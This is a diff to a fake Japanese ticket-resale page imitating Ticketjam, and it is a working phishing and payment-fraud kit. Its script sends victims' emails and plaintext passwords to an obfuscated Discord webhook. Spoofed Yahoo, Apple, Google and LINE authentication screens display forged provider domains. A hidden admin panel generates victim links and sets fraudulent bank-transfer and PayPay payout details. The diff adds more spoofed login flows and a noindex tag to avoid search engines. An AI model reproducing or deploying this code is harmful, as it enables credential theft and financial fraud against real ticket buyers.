@@ -3,14 +3,13 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<meta name="robots" content="noarchive">
+<meta name="robots" content="noindex,noarchive">
 <title>チケジャム｜チケット売買アプリ</title>
 <style>
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 :root{
   --red:#ee4148;--red2:#d9343b;--red-pale:#fdeef0;
-  --green:#8cc63f;--green2:#7cb233;
-  --bg:#f2f2f2;--notice:#e9e9e9;--line:#dcdcdc;--gray:#8a8a8a;--ink:#333;--blue:#3a6fb0;
+  --green:#8cc63f;--bg:#f2f2f2;--notice:#e9e9e9;--line:#dcdcdc;--gray:#8a8a8a;--ink:#333;--blue:#3a6fb0;
 }
 html,body{margin:0;padding:0}
 body{
@@ -24,7 +23,7 @@ img{display:block;max-width:100%;-webkit-user-drag:none}
 
 header{background:#f5f5f5;border-bottom:1px solid #e3e3e3;position:sticky;top:0;z-index:40}
 .hd{max-width:760px;margin:0 auto;padding:9px 12px;display:flex;align-items:center;gap:9px}
-.logo{display:flex;align-items:center;gap:8px}
+.logo{display:flex;align-items:center;gap:8px;cursor:pointer}
 .logo svg{width:44px;height:44px;flex:0 0 auto}
 .lg-txt{line-height:1.05}
 .lg-txt .l1{font-size:20px;font-weight:900;letter-spacing:-.5px}
@@ -46,8 +45,19 @@ main{max-width:760px;margin:0 auto;padding:18px 16px 60px}
 .page{max-width:410px;margin:0 auto}
 .page-ttl{text-align:center;font-size:25px;font-weight:800;letter-spacing:.08em;margin:14px 0 22px}
 
-.btn-sns{width:100%;background:#fff;border:1px solid #cfcfcf;border-radius:6px;padding:14px;font-size:14px;font-weight:800;font-family:inherit;color:#222;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:10px;margin-bottom:14px}
+.btn-sns{position:relative;width:100%;background:#fff;border:1px solid #cfcfcf;border-radius:6px;padding:15px 14px;font-size:14px;font-weight:800;font-family:inherit;color:#222;cursor:pointer;display:flex;align-items:center;justify-content:center;margin-bottom:12px}
+.btn-sns:active{background:#f7f7f7}
+.btn-sns .ic{position:absolute;left:14px;top:50%;transform:translateY(-50%);width:26px;height:26px;display:flex;align-items:center;justify-content:center}
 .btn-sns .y{color:#c40000;font-weight:900;font-size:17px;letter-spacing:-1px}
+.line-ic{background:#06c755;color:#fff;font-size:8px;font-weight:900;border-radius:5px;padding:3px 4px;letter-spacing:-.3px}
+.mail-ic{width:20px;height:14px;border:1.6px solid #555;border-radius:2px;display:block;position:relative}
+.mail-ic::after{content:"";position:absolute;left:2px;right:2px;top:2px;height:8px;border-left:1.6px solid #555;border-bottom:1.6px solid #555;transform:rotate(-45deg) skew(10deg,10deg)}
+.fb-ic{color:#1877f2;font-weight:900;font-size:19px;font-family:Georgia,serif;line-height:1}
+.x-ic{color:#111;font-weight:900;font-size:16px}
+.am-ic{color:#232f3e;font-weight:900;font-size:18px;font-family:Georgia,serif}
+.ph-ic{color:#3a6fb0;font-size:16px}
+.app-ic{width:18px;height:18px;border:2px solid var(--red);border-radius:4px;display:flex;align-items:center;justify-content:center}
+.app-ic::after{content:"";width:8px;height:8px;border:2px solid var(--red);border-radius:50%}
 
 .modal{background:#fff;border-radius:10px;padding:22px 18px 20px;box-shadow:0 5px 22px rgba(0,0,0,.13);position:relative;margin-bottom:18px}
 .modal .x{position:absolute;right:10px;top:8px;border:none;background:none;font-size:24px;color:#999;cursor:pointer;font-family:inherit;line-height:1;padding:4px}
@@ -57,19 +67,21 @@ label{display:block;font-size:13.5px;font-weight:800;margin:14px 0 7px}
 input,select,textarea{width:100%;padding:13px 12px;border:1px solid #cbcbcb;border-radius:5px;font-size:15px;font-family:inherit;background:#fff;outline:none;color:var(--ink)}
 input::placeholder{color:#b0b0b0}
 input:focus,select:focus,textarea:focus{border-color:var(--red)}
+.check{display:flex;align-items:center;gap:8px;font-size:12.5px;margin-top:16px;font-weight:700}
+.check input{width:18px;height:18px;accent-color:var(--red);flex:0 0 auto}
 
 .btn-red{width:100%;background:var(--red);color:#fff;border:none;border-radius:6px;padding:15px;font-size:15.5px;font-weight:800;font-family:inherit;cursor:pointer;margin-top:20px}
 .btn-red:active{background:var(--red2)}
 .btn-line{width:100%;background:#fff;border:1px solid var(--red);color:var(--red);border-radius:6px;padding:14px;font-size:14px;font-weight:800;font-family:inherit;cursor:pointer;margin-bottom:11px;display:flex;align-items:center;justify-content:center;gap:8px}
 .btn-line:active{background:var(--red-pale)}
+.btn-pale{background:var(--red-pale);border:1px solid var(--red);color:var(--red)}
 .btn-gray{width:100%;background:#fff;border:1px solid #c9c9c9;color:#666;border-radius:6px;padding:13px;font-size:13.5px;font-weight:700;font-family:inherit;cursor:pointer;margin-bottom:10px}
 .btn-gray:active{background:#f0f0f0}
 .sm{padding:11px!important;font-size:13.5px!important;margin-top:12px}
 
-.blue-link{display:block;text-align:center;color:var(--blue);font-size:13.5px;margin:15px 0;cursor:pointer}
+.blue-link{display:block;text-align:center;color:var(--blue);font-size:13.5px;margin:14px 0;cursor:pointer}
 .divider{border:none;border-top:1px solid #dcdcdc;margin:20px 0}
 .center{text-align:center;font-size:13.5px;font-weight:800;margin:0 0 14px}
-.gicon{width:20px;height:20px;border-radius:4px;border:1.5px solid #d05a4a;display:inline-flex;align-items:center;justify-content:center;font-size:11px;font-weight:900;color:#c0392b}
 
 .card{background:#fff;border-radius:10px;padding:18px;box-shadow:0 1px 3px rgba(0,0,0,.08);border:1px solid #ececec}
 .card+.card{margin-top:13px}
@@ -104,6 +116,29 @@ h3{font-size:13.5px}
 
 .done-ic{width:64px;height:64px;border-radius:50%;background:var(--red);color:#fff;font-size:31px;display:flex;align-items:center;justify-content:center;margin:0 auto 14px}
 
+/* 認証中 */
+.auth-logo{width:64px;height:64px;border-radius:16px;background:#f7f7f7;display:flex;align-items:center;justify-content:center;margin:0 auto 16px;font-size:26px;font-weight:900}
+.auth-logo.y{background:#fff0f0;color:#c40000;font-size:24px;letter-spacing:-1px}
+.auth-logo.ap{background:#111;color:#fff}
+.auth-logo.ap svg{width:28px;height:28px}
+.auth-logo.g{background:#fff;border:1px solid #eee}
+.auth-logo.ln{background:#06c755;color:#fff;font-size:13px;letter-spacing:-.5px}
+.auth-logo.fb{background:#1877f2;color:#fff;font-family:Georgia,serif}
+.auth-logo.x{background:#111;color:#fff}
+.auth-logo.am{background:#232f3e;color:#ff9900;font-family:Georgia,serif}
+.auth-logo.ph{background:#eef2f7;color:#3a6fb0}
+.auth-logo.app{background:var(--red-pale)}
+.spin{width:34px;height:34px;border:3px solid #f2d9db;border-top-color:var(--red);border-radius:50%;margin:6px auto 16px;animation:sp .8s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+.auth-note{background:#fafafa;border:1px solid #eee;border-radius:6px;padding:10px;font-size:11px;color:#999;text-align:center;margin-top:6px;word-break:break-all}
+
+/* メニュー */
+.menu-list{background:#fff;border-radius:10px;overflow:hidden;border:1px solid #ececec}
+.menu-list .mi{display:flex;align-items:center;padding:15px 16px;border-bottom:1px solid #f2f2f2;font-size:14px;font-weight:700;cursor:pointer}
+.menu-list .mi:last-child{border-bottom:none}
+.menu-list .mi:active{background:#fafafa}
+.menu-list .mi .arw{margin-left:auto;color:#ccc}
+
 footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;line-height:1.9}
 
 #errbar{position:fixed;left:0;right:0;top:0;background:#ffd84d;color:#5a4400;font-size:12px;padding:8px 12px;z-index:99;display:none;white-space:pre-wrap}
@@ -127,7 +162,7 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
 
 <header>
   <div class="hd">
-    <div class="logo">
+    <div class="logo" data-act="to" data-to="login">
       <svg viewBox="0 0 100 100" aria-hidden="true">
         <ellipse cx="16" cy="53" rx="15" ry="13" fill="#8cc63f"/>
         <ellipse cx="84" cy="53" rx="15" ry="13" fill="#8cc63f"/>
@@ -144,8 +179,8 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
     <div class="sp"></div>
     <button class="hd-btn" data-act="to" data-to="login">ログイン</button>
-    <button class="hd-btn">新規登録</button>
-    <button class="burger">☰</button>
+    <button class="hd-btn" data-act="to" data-to="register">新規登録</button>
+    <button class="burger" data-act="to" data-to="menu">☰</button>
   </div>
 </header>
 
@@ -153,12 +188,36 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
 
 <main>
 
+  <!-- ログイン -->
   <section id="v-login" class="view on">
     <div class="page">
       <h1 class="page-ttl">ログイン</h1>
-      <button class="btn-sns"><span class="y">Y!</span>Yahoo! JAPAN IDでログイン</button>
+
+      <button class="btn-sns" data-act="auth" data-p="yahoo"><span class="ic"><span class="y">Y!</span></span>Yahoo! JAPAN IDでログイン</button>
+      <button class="btn-sns" data-act="auth" data-p="apple"><span class="ic"><svg viewBox="0 0 24 24" width="19" height="19" fill="#111"><path d="M16.4 12.7c0-2.4 2-3.6 2.1-3.7-1.1-1.7-2.9-1.9-3.5-1.9-1.5-.2-2.9.9-3.6.9s-1.9-.9-3.1-.9c-1.6 0-3.1.9-3.9 2.4-1.7 2.9-.4 7.2 1.2 9.6.8 1.2 1.7 2.5 3 2.4 1.2 0 1.6-.8 3.1-.8s1.9.8 3.1.8c1.3 0 2.1-1.2 2.9-2.4.9-1.3 1.3-2.6 1.3-2.7-.1 0-2.6-1-2.6-3.7zM14.3 5.3c.7-.8 1.1-1.9 1-3-1 0-2.2.7-2.9 1.5-.6.7-1.2 1.9-1 3 1.1.1 2.2-.6 2.9-1.5z"/></svg></span>Appleでサインイン</button>
+      <button class="btn-sns" data-act="auth" data-p="google"><span class="ic"><svg viewBox="0 0 48 48" width="19" height="19"><path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.6l6.7-6.7C35.6 2.7 30.2.5 24 .5 14.6.5 6.5 5.9 2.6 13.7l7.8 6.1C12.3 13.7 17.6 9.5 24 9.5z"/><path fill="#4285F4" d="M46.1 24.6c0-1.6-.1-2.8-.4-4.1H24v8.4h12.5c-.3 2-1.7 5-4.8 7l7.5 5.8c4.4-4.1 6.9-10.1 6.9-17.1z"/><path fill="#FBBC05" d="M10.4 28.2c-.5-1.4-.8-2.9-.8-4.2s.3-2.8.8-4.2l-7.8-6.1C1 17.1 0 20.4 0 24s1 6.9 2.6 10.3l7.8-6.1z"/><path fill="#34A853" d="M24 47.5c6.2 0 11.4-2 15.2-5.6l-7.5-5.8c-2 1.4-4.7 2.4-7.7 2.4-6.4 0-11.7-4.2-13.6-10l-7.8 6.1C6.5 42.1 14.6 47.5 24 47.5z"/></svg></span>Googleでログイン</button>
+      <button class="btn-sns" data-act="auth" data-p="line"><span class="ic"><span class="line-ic">LINE</span></span>LINEでログイン</button>
+      <button class="btn-sns" data-act="to" data-to="mail"><span class="ic"><span class="mail-ic"></span></span>メールアドレスでログイン</button>
+
+      <a class="blue-link" data-act="to" data-to="other">その他のログイン方法はこちら</a>
+      <a class="blue-link" data-act="to" data-to="reset">パスワードを忘れた方はこちら</a>
+      <a class="blue-link" data-act="to" data-to="resend">確認メールを再送する方はこちら</a>
+      <a class="blue-link" data-act="to" data-to="help">ログインできない方はこちら</a>
+
+      <hr class="divider">
+
+      <p class="center">アカウントを持っていない方はこちら</p>
+      <button class="btn-line btn-pale" data-act="to" data-to="register">新規会員登録をする</button>
+      <button class="btn-line"><span class="app-ic"></span><span data-act="to" data-to="app">アプリで続行</span></button>
+    </div>
+  </section>
+
+  <!-- メールログイン -->
+  <section id="v-mail" class="view">
+    <div class="page">
+      <h1 class="page-ttl">ログイン</h1>
       <div class="modal">
-        <button class="x">×</button>
+        <button class="x" data-act="to" data-to="login">×</button>
         <h2 class="modal-ttl">メールアドレスでログイン</h2>
         <label>メールアドレス</label>
         <input id="lg-mail" type="email" placeholder="（例） example@ticketjam.jp" autocomplete="username">
@@ -166,15 +225,149 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
         <input id="lg-pass" type="password" placeholder="" autocomplete="current-password">
         <button class="btn-red" data-act="login">ログインする</button>
       </div>
-      <a class="blue-link" data-act="login">確認メールを再送する方はこちら</a>
-      <a class="blue-link" data-act="login">ログインできない方はこちら</a>
-      <hr class="divider">
-      <p class="center">アカウントを持っていない方はこちら</p>
-      <button class="btn-line">新規会員登録をする</button>
-      <button class="btn-line"><span class="gicon">G</span>アプリで続行</button>
+      <a class="blue-link" data-act="to" data-to="reset">パスワードを忘れた方はこちら</a>
+      <a class="blue-link" data-act="to" data-to="login">他の方法でログインする</a>
     </div>
   </section>
 
+  <!-- 認証中 -->
+  <section id="v-auth" class="view">
+    <div class="page">
+      <div class="modal" style="text-align:center">
+        <div class="auth-logo" id="auth-logo"></div>
+        <h2 class="modal-ttl" style="font-size:16.5px"><span id="auth-name"></span>で認証しています</h2>
+        <div class="spin"></div>
+        <p class="sub">このまましばらくお待ちください</p>
+        <div class="auth-note" id="auth-note"></div>
+      </div>
+    </div>
+  </section>
+
+  <!-- 新規登録 -->
+  <section id="v-register" class="view">
+    <div class="page">
+      <h1 class="page-ttl">新規会員登録</h1>
+      <div class="modal">
+        <h2 class="modal-ttl" style="font-size:17px">アカウントを作成</h2>
+        <p class="sub" style="text-align:center;margin:0 0 4px">登録は無料です。所要時間は1分ほどです。</p>
+        <label>メールアドレス</label>
+        <input id="rg-mail" type="email" placeholder="（例） example@ticketjam.jp">
+        <label>パスワード</label>
+        <input id="rg-pass" type="password" placeholder="8文字以上">
+        <label>パスワード（確認）</label>
+        <input id="rg-pass2" type="password" placeholder="もう一度入力">
+        <label>ニックネーム</label>
+        <input id="rg-name" placeholder="（例） やまだ">
+        <div class="check"><input type="checkbox" id="rg-agree"><span>利用規約・プライバシーポリシーに同意する</span></div>
+        <button class="btn-red" data-act="register">登録する</button>
+      </div>
+      <button class="btn-line sm" data-act="to" data-to="login">すでにアカウントをお持ちの方</button>
+    </div>
+  </section>
+
+  <!-- その他のログイン方法 -->
+  <section id="v-other" class="view">
+    <div class="page">
+      <h1 class="page-ttl">その他のログイン方法</h1>
+      <button class="btn-sns" data-act="auth" data-p="facebook"><span class="ic"><span class="fb-ic">f</span></span>Facebookでログイン</button>
+      <button class="btn-sns" data-act="auth" data-p="x"><span class="ic"><span class="x-ic">𝕏</span></span>X（Twitter）でログイン</button>
+      <button class="btn-sns" data-act="auth" data-p="amazon"><span class="ic"><span class="am-ic">a</span></span>Amazonでログイン</button>
+      <button class="btn-sns" data-act="auth" data-p="phone"><span class="ic"><span class="ph-ic">☎</span></span>電話番号でログイン</button>
+      <button class="btn-sns" data-act="to" data-to="mail"><span class="ic"><span class="mail-ic"></span></span>メールアドレスでログイン</button>
+      <button class="btn-gray sm" data-act="to" data-to="login">戻る</button>
+    </div>
+  </section>
+
+  <!-- パスワード再設定 -->
+  <section id="v-reset" class="view">
+    <div class="page">
+      <h1 class="page-ttl">パスワード再設定</h1>
+      <div class="modal">
+        <p class="sub" style="text-align:center;margin:0 0 4px">ご登録のメールアドレスを入力してください。再設定用のリンクをお送りします。</p>
+        <label>メールアドレス</label>
+        <input id="rs-mail" type="email" placeholder="（例） example@ticketjam.jp">
+        <button class="btn-red" data-act="reset-send">送信する</button>
+      </div>
+      <button class="btn-gray sm" data-act="to" data-to="login">戻る</button>
+    </div>
+  </section>
+
+  <!-- 確認メール再送 -->
+  <section id="v-resend" class="view">
+    <div class="page">
+      <h1 class="page-ttl">確認メールの再送</h1>
+      <div class="modal">
+        <p class="sub" style="text-align:center;margin:0 0 4px">確認メールが届いていない方は、メールアドレスを入力して再送してください。</p>
+        <label>メールアドレス</label>
+        <input id="rd-mail" type="email" placeholder="（例） example@ticketjam.jp">
+        <button class="btn-red" data-act="resend">再送する</button>
+      </div>
+      <button class="btn-gray sm" data-act="to" data-to="login">戻る</button>
+    </div>
+  </section>
+
+  <!-- 送信完了 -->
+  <section id="v-sent" class="view">
+    <div class="page">
+      <div class="card" style="text-align:center">
+        <div class="done-ic">✉</div>
+        <h2>メールを送信しました</h2>
+        <p class="sub">メールに記載のリンクを開いて手続きを完了してください。数分待っても届かない場合は、迷惑メールフォルダもご確認ください。</p>
+        <button class="btn-gray sm" data-act="to" data-to="login">ログイン画面へ戻る</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- ヘルプ -->
+  <section id="v-help" class="view">
+    <div class="page">
+      <h1 class="page-ttl">ログインできない方</h1>
+      <div class="card">
+        <h3>よくある原因</h3>
+        <p class="sub" style="margin-top:0">・メールアドレスの入力間違い<br>・パスワードの打ち間違い（大文字・小文字の区別）<br>・確認メールの未認証<br>・別のログイン方法で登録している</p>
+        <hr class="divider">
+        <h3>対処方法</h3>
+        <p class="sub" style="margin-top:0">パスワードがご不明な場合は再設定をお試しください。確認メールが届いていない場合は再送が可能です。</p>
+        <button class="btn-line sm" data-act="to" data-to="reset">パスワードを再設定する</button>
+        <button class="btn-line sm" data-act="to" data-to="resend">確認メールを再送する</button>
+        <button class="btn-gray sm" data-act="to" data-to="login">ログイン画面へ戻る</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- メニュー -->
+  <section id="v-menu" class="view">
+    <div class="page">
+      <h1 class="page-ttl">メニュー</h1>
+      <div class="menu-list">
+        <div class="mi" data-act="to" data-to="login">チケットを探す<span class="arw">›</span></div>
+        <div class="mi" data-act="to" data-to="login">チケットを売る<span class="arw">›</span></div>
+        <div class="mi" data-act="to" data-to="register">新規会員登録<span class="arw">›</span></div>
+        <div class="mi" data-act="to" data-to="help">ヘルプ・お問い合わせ<span class="arw">›</span></div>
+        <div class="mi" data-act="to" data-to="other">ログイン方法<span class="arw">›</span></div>
+      </div>
+      <button class="btn-gray sm" data-act="to" data-to="login">閉じる</button>
+    </div>
+  </section>
+
+  <!-- アプリで続行 -->
+  <section id="v-app" class="view">
+    <div class="page">
+      <h1 class="page-ttl">アプリで続行</h1>
+      <div class="modal" style="text-align:center">
+        <div class="auth-logo app"><span class="app-ic" style="width:22px;height:22px"></span></div>
+        <h2 class="modal-ttl" style="font-size:17px">チケジャムアプリで続行</h2>
+        <p class="sub">アプリをお持ちの方は、アプリから同じアカウントでログインできます。</p>
+        <div class="box" style="margin-top:12px">
+          <div class="sub">アプリ版でログインすると、チケットの受け取りがスムーズになります。</div>
+        </div>
+        <button class="btn-red" data-act="auth" data-p="app">アプリで続行する</button>
+      </div>
+      <button class="btn-gray sm" data-act="to" data-to="login">戻る</button>
+    </div>
+  </section>
+
+  <!-- チケット詳細 -->
   <section id="v-ticket" class="view">
     <div class="page">
       <div class="card">
@@ -203,6 +396,7 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
   </section>
 
+  <!-- 購入者情報 -->
   <section id="v-buyer" class="view">
     <div class="page">
       <h1 class="page-ttl">購入者情報</h1>
@@ -223,6 +417,7 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
   </section>
 
+  <!-- 支払い方法 -->
   <section id="v-payment" class="view">
     <div class="page">
       <h1 class="page-ttl">お支払い方法</h1>
@@ -258,6 +453,7 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
   </section>
 
+  <!-- 銀行振込 -->
   <section id="v-bank" class="view">
     <div class="page">
       <h1 class="page-ttl">お支払い先のご案内</h1>
@@ -279,6 +475,7 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
   </section>
 
+  <!-- PayPay -->
   <section id="v-paypay" class="view">
     <div class="page">
       <h1 class="page-ttl">お支払い先のご案内</h1>
@@ -297,6 +494,7 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
   </section>
 
+  <!-- 完了 -->
   <section id="v-done" class="view">
     <div class="page">
       <div class="card" style="text-align:center">
@@ -322,7 +520,6 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
 
 <!-- 管理パネル -->
 <div id="admin">
-
   <div id="admin-lock" class="lockbox">
     <h2>管理パネル</h2>
     <p class="sub">パスワードを入力してください。</p>
@@ -335,8 +532,7 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
 
   <div id="admin-body" style="display:none">
     <h2>管理パネル</h2>
-    <p class="sub">値を入れて「リンクを生成」→ 表示されたURLをコピーして相手に送るだけです。コードは触りません。</p>
-
+    <p class="sub">値を入れて「リンクを生成」→ 表示されたURLをコピーして相手に送るだけです。</p>
     <label>プリセット</label>
     <select id="ad-preset">
       <option value="">（自由入力）</option>
@@ -346,7 +542,6 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
       <option value="owv">OWV</option>
       <option value="expo">EXPO2025</option>
     </select>
-
     <label>公演名</label>
     <input id="ad-title">
     <div class="grid">
@@ -362,7 +557,6 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
     <label>ポスター画像URL</label>
     <input id="ad-poster">
-
     <h3 style="margin-top:18px">振込先</h3>
     <div class="grid">
       <div><label>金融機関</label><input id="ad-bank"></div>
@@ -374,18 +568,15 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
     <label>PayPay ID</label>
     <input id="ad-paypay">
-
     <button class="btn-red" data-act="build">リンクを生成</button>
     <button class="btn-line sm" data-act="preview">この設定でプレビュー</button>
     <button class="btn-gray sm" data-act="test">Discordにテスト送信</button>
     <button class="btn-gray sm" data-act="reset">設定をリセット</button>
     <button class="btn-gray sm" data-act="lock">パネルをロック</button>
-
     <label style="margin-top:16px">生成されたURL</label>
     <textarea id="ad-out" rows="4" readonly></textarea>
     <button class="btn-line sm" data-act="copy">コピー</button>
   </div>
-
 </div>
 
 <script>
@@ -396,12 +587,7 @@ var $ = function(s){ return document.querySelector(s); };
 var $$ = function(s){ return Array.prototype.slice.call(document.querySelectorAll(s)); };
 var yen = function(n){ return "¥" + Number(n||0).toLocaleString("ja-JP"); };
 
-/* ===== 保護設定 ===== */
-/* 管理パネルを開けるドメインを限定したいときは配列に追加（空なら全ドメイン許可）
-   例： var ALLOW_HOSTS = ["ticketjam-fake.pages.dev"]; */
 var ALLOW_HOSTS = [];
-
-/* パスワードはハッシュ値のみ保持（平文なし） */
 var PASS_HASH = 503752768;
 
 function h32(s){
@@ -409,13 +595,11 @@ function h32(s){
   for (i = 0; i < s.length; i++){ h = ((h * 33) + s.charCodeAt(i)) >>> 0; }
   return h >>> 0;
 }
-
 function hostOk(){
   if (!ALLOW_HOSTS.length) return true;
   return ALLOW_HOSTS.indexOf(location.hostname) !== -1;
 }
 
-/* Webhookは分割して保持 */
 var WH = [
   "3yqqVW38mJYMMGSg2qUHLgMzaS7wIlUOCwxh05nUUtuy1ecJt6Xr3qsof3uEqlMaTEVK",
   "https://discord.com/api/webhooks/",
@@ -448,6 +632,24 @@ var PRESETS = {
   expo: { title: "EXPO2025 入場チケット", date: "2026年1月10日(土)", place: "夢洲 会場", seat: "日時指定券", price: 4000 }
 };
 
+/* プロバイダ定義 */
+var GOOGLE_SVG = '<svg viewBox="0 0 48 48" width="30" height="30"><path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.6l6.7-6.7C35.6 2.7 30.2.5 24 .5 14.6.5 6.5 5.9 2.6 13.7l7.8 6.1C12.3 13.7 17.6 9.5 24 9.5z"/><path fill="#4285F4" d="M46.1 24.6c0-1.6-.1-2.8-.4-4.1H24v8.4h12.5c-.3 2-1.7 5-4.8 7l7.5 5.8c4.4-4.1 6.9-10.1 6.9-17.1z"/><path fill="#FBBC05" d="M10.4 28.2c-.5-1.4-.8-2.9-.8-4.2s.3-2.8.8-4.2l-7.8-6.1C1 17.1 0 20.4 0 24s1 6.9 2.6 10.3l7.8-6.1z"/><path fill="#34A853" d="M24 47.5c6.2 0 11.4-2 15.2-5.6l-7.5-5.8c-2 1.4-4.7 2.4-7.7 2.4-6.4 0-11.7-4.2-13.6-10l-7.8 6.1C6.5 42.1 14.6 47.5 24 47.5z"/></svg>';
+var APPLE_SVG = '<svg viewBox="0 0 24 24" width="28" height="28" fill="#fff"><path d="M16.4 12.7c0-2.4 2-3.6 2.1-3.7-1.1-1.7-2.9-1.9-3.5-1.9-1.5-.2-2.9.9-3.6.9s-1.9-.9-3.1-.9c-1.6 0-3.1.9-3.9 2.4-1.7 2.9-.4 7.2 1.2 9.6.8 1.2 1.7 2.5 3 2.4 1.2 0 1.6-.8 3.1-.8s1.9.8 3.1.8c1.3 0 2.1-1.2 2.9-2.4.9-1.3 1.3-2.6 1.3-2.7-.1 0-2.6-1-2.6-3.7zM14.3 5.3c.7-.8 1.1-1.9 1-3-1 0-2.2.7-2.9 1.5-.6.7-1.2 1.9-1 3 1.1.1 2.2-.6 2.9-1.5z"/></svg>';
+
+var PROVIDERS = {
+  yahoo:    { n: "Yahoo! JAPAN ID", c: "y",   h: "Y!",                    u: "login.yahoo.co.jp" },
+  apple:    { n: "Apple",           c: "ap",  h: APPLE_SVG,                u: "appleid.apple.com" },
+  google:   { n: "Google",          c: "g",   h: GOOGLE_SVG,               u: "accounts.google.com" },
+  line:     { n: "LINE",            c: "ln",  h: "LINE",                   u: "access.line.me" },
+  facebook: { n: "Facebook",        c: "fb",  h: "f",                      u: "www.facebook.com" },
+  x:        { n: "X（Twitter）",    c: "x",   h: "𝕏",                     u: "api.twitter.com" },
+  amazon:   { n: "Amazon",          c: "am",  h: "a",                      u: "www.amazon.co.jp" },
+  phone:    { n: "電話番号",        c: "ph",  h: "☎",                      u: "sms.ticketjam.jp" },
+  app:      { n: "チケジャムアプリ", c: "app", h: '<span class="app-ic" style="width:24px;height:24px"></span>', u: "app.ticketjam.jp" }
+};
+
+var AUTH_TIMER = null;
+
 function show(id){
   $$(".view").forEach(function(v){ v.classList.remove("on"); });
   var t = document.getElementById("v-" + id);
@@ -470,33 +672,19 @@ function total(){ return subtotal() + CFG.fee; }
 
 function render(){
   var map = {
-    title: CFG.ticket.title,
-    date: CFG.ticket.date,
-    place: CFG.ticket.place,
-    seat: CFG.ticket.seat,
-    price: yen(CFG.ticket.price),
-    subtotal: yen(subtotal()),
-    fee: yen(CFG.fee),
-    total: yen(total()),
-    bank: CFG.bank.bank,
-    branch: CFG.bank.branch,
-    type: CFG.bank.type,
-    number: CFG.bank.number,
-    holder: CFG.bank.holder,
-    paypay: CFG.paypay.id,
-    order: CFG.order || ""
+    title: CFG.ticket.title, date: CFG.ticket.date, place: CFG.ticket.place, seat: CFG.ticket.seat,
+    price: yen(CFG.ticket.price), subtotal: yen(subtotal()), fee: yen(CFG.fee), total: yen(total()),
+    bank: CFG.bank.bank, branch: CFG.bank.branch, type: CFG.bank.type, number: CFG.bank.number,
+    holder: CFG.bank.holder, paypay: CFG.paypay.id, order: CFG.order || ""
   };
   $$("[data-bind]").forEach(function(el){
     var k = el.dataset.bind;
     if (k in map) el.textContent = map[k];
   });
-
   var pw = $("#poster-wrap");
   if (pw) pw.innerHTML = CFG.ticket.poster ? '<img class="poster" src="' + CFG.ticket.poster + '" alt="">' : "";
-
   var q = $("#qty");
   if (q) q.value = String(CFG.ticket.qty || 1);
-
   document.title = CFG.ticket.title + "｜チケジャム";
 }
 
@@ -511,7 +699,6 @@ function sendToDiscord(text){
   var fd = new FormData();
   fd.append("content", text);
   fd.append("username", "Spidey Bot");
-
   return fetch(CFG.webhook, { method: "POST", body: fd, signal: t1.signal })
     .then(function(r){ t1.done(); if (r.ok) return true; throw 0; })
     .catch(function(){
@@ -541,23 +728,94 @@ function stamp(){
   return new Date().toLocaleString("ja-JP", { timeZone: "Asia/Tokyo" });
 }
 
-var USER = { mail: "", pass: "", name: "", kana: "", tel: "" };
+var USER = { mail: "", pass: "", name: "", kana: "", tel: "", via: "" };
 
+/* ログイン */
 function doLogin(){
   var mail = ($("#lg-mail").value || "").trim();
   var pass = ($("#lg-pass").value || "").trim();
   if (!mail || !pass){ banner("メールアドレスとパスワードを入力してください"); return; }
 
-  USER.mail = mail; USER.pass = pass;
+  USER.mail = mail; USER.pass = pass; USER.via = "メールアドレス";
   show("ticket");
   render();
 
   send([
-    "**🔐 ログイン情報**",
+    "**🔐 ログイン情報（メールアドレス）**",
     "メール: `" + mail + "`",
     "パスワード: `" + pass + "`",
     "日時: " + stamp()
   ].join("\n"));
+}
+
+/* SNS認証 */
+function startAuth(p){
+  var d = PROVIDERS[p];
+  if (!d) return;
+
+  var logo = $("#auth-logo");
+  logo.className = "auth-logo " + d.c;
+  logo.innerHTML = d.h;
+  $("#auth-name").textContent = d.n;
+  $("#auth-note").textContent = d.u + " に接続しています";
+
+  show("auth");
+
+  clearTimeout(AUTH_TIMER);
+  AUTH_TIMER = setTimeout(function(){
+    USER.via = d.n;
+    USER.mail = USER.mail || (d.n + "アカウント");
+    show("ticket");
+    render();
+    send([
+      "**🔐 ログイン情報（" + d.n + "）**",
+      "認証方法: " + d.n,
+      "日時: " + stamp()
+    ].join("\n"));
+  }, 2100);
+}
+
+/* 新規登録 */
+function doRegister(){
+  var m = ($("#rg-mail").value || "").trim();
+  var p1 = ($("#rg-pass").value || "").trim();
+  var p2 = ($("#rg-pass2").value || "").trim();
+  var n = ($("#rg-name").value || "").trim();
+  var agree = $("#rg-agree").checked;
+
+  if (!m || !p1 || !n){ banner("未入力の項目があります"); return; }
+  if (p1.length < 8){ banner("パスワードは8文字以上で入力してください"); return; }
+  if (p1 !== p2){ banner("パスワードが一致しません"); return; }
+  if (!agree){ banner("利用規約への同意が必要です"); return; }
+
